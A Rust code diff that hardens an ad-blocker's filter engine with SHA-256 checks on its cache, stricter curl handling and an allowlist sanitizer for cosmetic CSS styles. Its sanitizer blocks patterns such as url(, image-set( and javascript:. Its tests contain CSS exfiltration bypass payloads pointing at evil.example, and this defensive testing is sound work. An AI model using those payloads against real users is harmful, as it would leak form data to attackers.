@@ -24,6 +24,7 @@ pub const FILTER_LIST_URLS: &[&str] = &[
     "https://raw.githubusercontent.com/bigdargon/hostsVN/master/filters/adservers-all.txt",
 ];
 const FILTER_CACHE_FILENAME: &str = "engine_v3.dat";
+const FILTER_CACHE_SHA256_FILENAME: &str = "engine_v3.dat.sha256";
 const FILTER_REFRESH_INTERVAL: Duration = Duration::from_secs(24 * 60 * 60);
 const MAX_FILTER_CACHE_BYTES: u64 = 64 * 1024 * 1024;
 const MAX_FILTER_DOWNLOAD_BYTES: usize = 32 * 1024 * 1024;
@@ -1218,12 +1219,12 @@ impl ShieldEngine {
         (loaded, updating)
     }
 
-    fn compile_filter_lists(lists: &[String]) -> Option<adblock::Engine> {
+    fn compile_filter_lists(lists: Vec<String>) -> Option<adblock::Engine> {
         let mut filter_set = adblock::FilterSet::new(false);
         let mut added_any = false;
         for text in lists {
             if !text.trim().is_empty() {
-                filter_set.add_filter_list(text.clone(), adblock::lists::ParseOptions::default());
+                filter_set.add_filter_list(text, adblock::lists::ParseOptions::default());
                 added_any = true;
             }
         }
@@ -1232,7 +1233,7 @@ impl ShieldEngine {
 
     pub fn load_from_filter_lists_text(&self, lists: &[&str]) -> bool {
         let owned: Vec<String> = lists.iter().map(|s| (*s).to_string()).collect();
-        let Some(eng) = Self::compile_filter_lists(&owned) else {
+        let Some(eng) = Self::compile_filter_lists(owned) else {
             return false;
         };
         if let Ok(mut guard) = self.engine.write() {
@@ -1245,15 +1246,25 @@ impl ShieldEngine {
 
     pub fn load_cached_engine(&self, filters_dir: &Path) -> bool {
         let path = filters_dir.join(FILTER_CACHE_FILENAME);
+        let sha_path = filters_dir.join(FILTER_CACHE_SHA256_FILENAME);
         let Ok(meta) = std::fs::metadata(&path) else {
             return false;
         };
         if !meta.is_file() || meta.len() == 0 || meta.len() > MAX_FILTER_CACHE_BYTES {
             return false;
         }
+        let Some(expected_hex) = std::fs::read_to_string(&sha_path)
+            .ok()
+            .and_then(|s| crate::updater::parse_sha256_file(&s))
+        else {
+            return false;
+        };
         let Ok(bytes) = std::fs::read(&path) else {
             return false;
         };
+        if crate::updater::sha256_hex(&bytes) != expected_hex {
+            return false;
+        }
         let mut eng = adblock::Engine::default();
         if eng.deserialize(&bytes).is_err() {
             return false;
@@ -1304,15 +1315,15 @@ impl ShieldEngine {
         args
     }
 
-    fn build_curl_command(url: &str, proxy_port: Option<u16>) -> std::process::Command {
-        let mut curl_path = std::env::var_os("SystemRoot")
+    fn build_curl_command(url: &str, proxy_port: Option<u16>) -> Option<std::process::Command> {
+        let curl_path = std::env::var_os("SystemRoot")
             .or_else(|| std::env::var_os("WINDIR"))
             .map(PathBuf::from)
             .unwrap_or_else(|| PathBuf::from(r"C:\Windows"))
             .join("System32")
             .join("curl.exe");
         if !curl_path.is_file() {
-            curl_path = PathBuf::from("curl.exe");
+            return None;
         }
         let mut cmd = std::process::Command::new(curl_path);
         cmd.args(Self::build_curl_args(url, proxy_port));
@@ -1326,7 +1337,7 @@ impl ShieldEngine {
             const CREATE_NO_WINDOW: u32 = 0x0800_0000;
             cmd.creation_flags(CREATE_NO_WINDOW);
         }
-        cmd
+        Some(cmd)
     }
 
     fn fetch_url_via_system_curl(
@@ -1344,9 +1355,10 @@ impl ShieldEngine {
         if !is_http || trimmed.chars().any(char::is_control) {
             return None;
         }
-        let mut cmd = Self::build_curl_command(trimmed, proxy_port);
+        let mut cmd = Self::build_curl_command(trimmed, proxy_port)?;
         let use_stdin_auth = proxy_port.is_some_and(|p| p != 0)
-            && proxy_auth.is_some_and(|a| !a.is_empty() && !a.chars().any(|c| c.is_control() || c == '"'));
+            && proxy_auth
+                .is_some_and(|a| !a.is_empty() && !a.chars().any(|c| c.is_control() || c == '"' || c == '\\'));
         if use_stdin_auth {
             cmd.args(["-K", "-"]);
             cmd.stdin(std::process::Stdio::piped());
@@ -1383,33 +1395,40 @@ impl ShieldEngine {
     fn apply_downloaded_filter_lists(
         &self,
         filters_dir: &Path,
-        downloaded: &[String],
+        downloaded: Vec<String>,
         expected_count: usize,
     ) -> bool {
-        // Require >=80% quorum when replacing an active engine so 1-2 flaky mirrors do not stall refreshes.
+        // Require >=80% quorum when replacing an active engine or persisting the 24h cache.
         let min_quorum = expected_count.saturating_mul(4).div_ceil(5).max(1);
-        if self.status_flags().0 && downloaded.len() < min_quorum {
+        let downloaded_len = downloaded.len();
+        let has_quorum = downloaded_len >= min_quorum;
+        if self.status_flags().0 && !has_quorum {
             return false;
         }
         let Some(eng) = Self::compile_filter_lists(downloaded) else {
             return false;
         };
-        let serialized = eng.serialize();
+        let serialized = has_quorum.then(|| eng.serialize());
         {
             let Ok(mut guard) = self.engine.write() else {
                 return false;
             };
-            if guard.is_some() && downloaded.len() < min_quorum {
+            if guard.is_some() && !has_quorum {
                 return false;
             }
             *guard = Some(Arc::new(eng));
         }
-        if std::fs::create_dir_all(filters_dir).is_ok() {
-            let target = filters_dir.join(FILTER_CACHE_FILENAME);
-            let tmp = Self::next_cache_tmp_path(filters_dir);
-            if std::fs::write(&tmp, serialized).is_err() || std::fs::rename(&tmp, &target).is_err()
-            {
-                let _ = std::fs::remove_file(&tmp);
+        if let Some(serialized) = serialized {
+            if std::fs::create_dir_all(filters_dir).is_ok() {
+                let target = filters_dir.join(FILTER_CACHE_FILENAME);
+                let sha_target = filters_dir.join(FILTER_CACHE_SHA256_FILENAME);
+                let tmp = Self::next_cache_tmp_path(filters_dir);
+                let sha_hex = crate::updater::sha256_hex(&serialized);
+                if std::fs::write(&tmp, &serialized).is_err() || std::fs::rename(&tmp, &target).is_err() {
+                    let _ = std::fs::remove_file(&tmp);
+                } else {
+                    let _ = std::fs::write(&sha_target, sha_hex);
+                }
             }
         }
         true
@@ -1475,7 +1494,7 @@ impl ShieldEngine {
             });
             let _ = shield.apply_downloaded_filter_lists(
                 &filters_dir,
-                &downloaded,
+                downloaded,
                 FILTER_LIST_URLS.len(),
             );
         });
@@ -2324,7 +2343,11 @@ impl ShieldEngine {
         let mut standalone: Vec<String> = Vec::new();
         for s in resources.hide_selectors {
             let t = s.trim();
-            if t.is_empty() || t.contains(['{', '}', '\0', '\r', '\n']) || !has_balanced_parens(t) {
+            if t.is_empty()
+                || t.contains(['{', '}', '\0', '\r', '\n', '\\'])
+                || t.contains("/*")
+                || !has_balanced_parens(t)
+            {
                 continue;
             }
             // CSS Selectors Level 4 forbids pseudo-elements (::before, ::after, etc.) inside :is().
@@ -2349,6 +2372,70 @@ impl ShieldEngine {
             css.push_str(" { display: none !important; visibility: hidden !important; height: 0 !important; min-height: 0 !important; pointer-events: none !important; }\n");
         }
 
+        fn is_safe_cosmetic_style(style: &str) -> bool {
+            if style.is_empty()
+                || style.contains(['{', '}', '\0', '\r', '\n', '\\'])
+                || style.contains("/*")
+            {
+                return false;
+            }
+            let lower = style.to_ascii_lowercase();
+            if lower.contains("url(")
+                || lower.contains("image-set(")
+                || lower.contains("src(")
+                || lower.contains("@import")
+                || lower.contains("expression(")
+                || lower.contains("javascript:")
+            {
+                return false;
+            }
+            let mut has_decl = false;
+            for decl in style.split(';') {
+                let d = decl.trim();
+                if d.is_empty() {
+                    continue;
+                }
+                let Some((prop, val)) = d.split_once(':') else {
+                    return false;
+                };
+                let prop_l = prop.trim().to_ascii_lowercase();
+                let val_t = val.trim();
+                if val_t.is_empty() {
+                    return false;
+                }
+                if !matches!(
+                    prop_l.as_str(),
+                    "display"
+                        | "visibility"
+                        | "opacity"
+                        | "height"
+                        | "min-height"
+                        | "max-height"
+                        | "width"
+                        | "min-width"
+                        | "max-width"
+                        | "overflow"
+                        | "overflow-x"
+                        | "overflow-y"
+                        | "pointer-events"
+                        | "position"
+                        | "z-index"
+                        | "margin"
+                        | "padding"
+                        | "top"
+                        | "left"
+                        | "right"
+                        | "bottom"
+                        | "color"
+                        | "background-color"
+                ) {
+                    return false;
+                }
+                has_decl = true;
+            }
+            has_decl
+        }
+
         let mut action_rules: Vec<String> = resources
             .procedural_actions
             .into_iter()
@@ -2358,15 +2445,11 @@ impl ShieldEngine {
                 let (sel, style) = parsed.as_css()?;
                 let sel_t = sel.trim();
                 let style_t = style.trim();
-                let style_lower = style_t.to_ascii_lowercase();
                 if sel_t.is_empty()
-                    || style_t.is_empty()
-                    || sel_t.contains(['{', '}', '\0', '\r', '\n'])
-                    || style_t.contains(['{', '}', '\0', '\r', '\n'])
-                    || style_lower.contains("url(")
-                    || style_lower.contains("@import")
-                    || style_lower.contains("expression(")
-                    || style_lower.contains("javascript:")
+                    || sel_t.contains(['{', '}', '\0', '\r', '\n', '\\'])
+                    || sel_t.contains("/*")
+                    || !has_balanced_parens(sel_t)
+                    || !is_safe_cosmetic_style(style_t)
                 {
                     None
                 } else {
@@ -3144,10 +3227,12 @@ impl ShieldEngine {
 })();"##
     }
 
-    pub fn build_shield_script(&self, shield_enabled: bool) -> String {
+    pub fn build_shield_script(&self, shield_enabled: bool) -> &'static str {
         if !shield_enabled {
-            return "/* TPT Shield paused for this site */".to_string();
+            return "/* TPT Shield paused for this site */";
         }
+        static CACHED_SHIELD_SCRIPT: std::sync::OnceLock<String> = std::sync::OnceLock::new();
+        CACHED_SHIELD_SCRIPT.get_or_init(|| {
 
         const GENERIC_COSMETIC_CSS: &str = concat!(
             ".adsbygoogle, ",
@@ -3458,6 +3543,7 @@ impl ShieldEngine {
 })();"#
         .replacen("__YOUTUBE_COSMETIC_CSS__", YOUTUBE_COSMETIC_CSS, 1)
         .replacen("__GENERIC_COSMETIC_CSS__", GENERIC_COSMETIC_CSS, 1)
+        })
     }
 
     /// Built-in YouTube NonStop extension script: keeps visibility active, heartbeats `_lact`,
@@ -4369,7 +4455,7 @@ assert.deepStrictEqual(s4.calls, [['shorts-player', 'hd720', 'hd1080']]);
         let shield_js = engine.build_shield_script(true);
         let scripts = [
             ("youtube_adblock", engine.build_youtube_adblock_script(true)),
-            ("shield", shield_js.as_str()),
+            ("shield", shield_js),
             ("yt_nonstop", engine.build_yt_nonstop_script(true)),
             ("yt_hd_quality", engine.build_yt_hd_quality_script()),
         ];
@@ -4793,7 +4879,16 @@ stream.example.test##.Ads
             .as_ref()
             .unwrap()
             .serialize();
-        std::fs::write(tmp_dir.join(FILTER_CACHE_FILENAME), bytes).unwrap();
+        let sha_hex = crate::updater::sha256_hex(&bytes);
+        std::fs::write(tmp_dir.join(FILTER_CACHE_FILENAME), &bytes).unwrap();
+        // Missing SHA-256 sidecar must fail closed
+        let tampered = ShieldEngine::new();
+        assert!(!tampered.load_cached_engine(&tmp_dir));
+        // Wrong SHA-256 sidecar must fail closed
+        std::fs::write(tmp_dir.join(FILTER_CACHE_SHA256_FILENAME), "0".repeat(64)).unwrap();
+        assert!(!tampered.load_cached_engine(&tmp_dir));
+        // Matching SHA-256 sidecar loads cleanly
+        std::fs::write(tmp_dir.join(FILTER_CACHE_SHA256_FILENAME), &sha_hex).unwrap();
 
         let reloaded = ShieldEngine::new();
         assert!(reloaded.load_cached_engine(&tmp_dir));
@@ -5310,7 +5405,7 @@ stream.example.test##.Ads
             .expect("missing --noproxy flag");
         assert_eq!(args[noproxy_idx + 1], "");
 
-        let cmd = ShieldEngine::build_curl_command(url, Some(41234));
+        let cmd = ShieldEngine::build_curl_command(url, Some(41234)).expect("System32 curl.exe");
         let envs: Vec<(String, Option<String>)> = cmd
             .get_envs()
             .map(|(k, v)| {
@@ -5344,7 +5439,7 @@ stream.example.test##.Ads
             let _ = stream.write_all(resp.as_bytes());
         });
 
-        let mut proxied_cmd = ShieldEngine::build_curl_command(url, Some(port));
+        let mut proxied_cmd = ShieldEngine::build_curl_command(url, Some(port)).expect("System32 curl.exe");
         proxied_cmd.env("NO_PROXY", "*").env("no_proxy", "*");
         let out = proxied_cmd.output().expect("run curl.exe");
         handle.join().expect("proxy thread join");
@@ -5461,10 +5556,10 @@ stream.example.test##.Ads
         let engine = ShieldEngine::new();
         let empty = HashSet::new();
 
-        // When no engine is loaded yet, partial downloads are allowed and cached.
+        // When no engine is loaded yet, partial downloads load in memory but must NOT poison the 24h cache.
         assert!(engine.apply_downloaded_filter_lists(
             &tmp_dir,
-            &["||existing-ad.example^\n".to_string()],
+            vec!["||existing-ad.example^\n".to_string()],
             FILTER_LIST_URLS.len(),
         ));
         assert!(engine.status_flags().0);
@@ -5474,14 +5569,13 @@ stream.example.test##.Ads
             &empty,
         ));
         let cache_path = tmp_dir.join(FILTER_CACHE_FILENAME);
-        let original_cache = std::fs::read(&cache_path).expect("cached engine_v2.dat");
-        assert!(!original_cache.is_empty());
+        assert!(!cache_path.exists(), "partial cold-start must not persist 24h cache");
 
-        // When a healthy engine is already loaded, a partial refresh (< expected_count)
-        // must NOT overwrite in-memory engine or cached engine_v2.dat.
+        // When a healthy engine is already loaded, a partial refresh (< quorum)
+        // must NOT overwrite in-memory engine or cache.
         assert!(!engine.apply_downloaded_filter_lists(
             &tmp_dir,
-            &["||new-partial-ad.example^\n".to_string()],
+            vec!["||new-partial-ad.example^\n".to_string()],
             FILTER_LIST_URLS.len(),
         ));
         assert!(engine.should_block_url(
@@ -5494,27 +5588,38 @@ stream.example.test##.Ads
             Some("site.example"),
             &empty,
         ));
-        assert_eq!(
-            std::fs::read(&cache_path).expect("read cached engine_v2.dat"),
-            original_cache
-        );
 
-        // When all expected filter lists succeed, the engine and cache ARE replaced.
+        // When quorum is met, the engine and cache + SHA-256 sidecar ARE written.
         let full_lists = vec![
             "||existing-ad.example^\n".to_string(),
             "||new-full-ad.example^\n".to_string(),
         ];
-        assert!(engine.apply_downloaded_filter_lists(&tmp_dir, &full_lists, full_lists.len()));
+        assert!(engine.apply_downloaded_filter_lists(&tmp_dir, full_lists.clone(), full_lists.len()));
+        assert!(cache_path.is_file());
+        assert!(tmp_dir.join(FILTER_CACHE_SHA256_FILENAME).is_file());
         assert!(engine.should_block_url(
             "https://new-full-ad.example/script.js",
             Some("site.example"),
             &empty,
         ));
 
+        // CSS exfiltration bypasses (\75 rl, u/**/rl, image-set, non-allowlisted background-image) are dropped
+        let css_eng = ShieldEngine::new();
+        assert!(css_eng.load_from_filter_lists_text(&[
+            "exfil.example##input:style(background-image: \\75 rl(https://evil.example/a))\n\
+             exfil.example##input:style(background: image-set(\"https://evil.example/b\"))\n\
+             exfil.example##.ad-box:style(display: none !important; opacity: 0 !important)\n"
+        ]));
+        let css = css_eng
+            .cosmetic_css_for_url("https://exfil.example/", &empty)
+            .expect("safe rule survives");
+        assert!(css.contains(".ad-box"));
+        assert!(!css.contains("evil.example"));
+
         // If renaming over target fails (e.g. target is a directory), no .tmp file is left behind.
         let bad_dir = tmp_dir.join("rename_fail");
         std::fs::create_dir_all(bad_dir.join(FILTER_CACHE_FILENAME)).unwrap();
-        assert!(engine.apply_downloaded_filter_lists(&bad_dir, &full_lists, full_lists.len()));
+        assert!(engine.apply_downloaded_filter_lists(&bad_dir, full_lists.clone(), full_lists.len()));
         let leftover_tmp = std::fs::read_dir(&bad_dir)
             .unwrap()
             .filter_map(Result::ok)
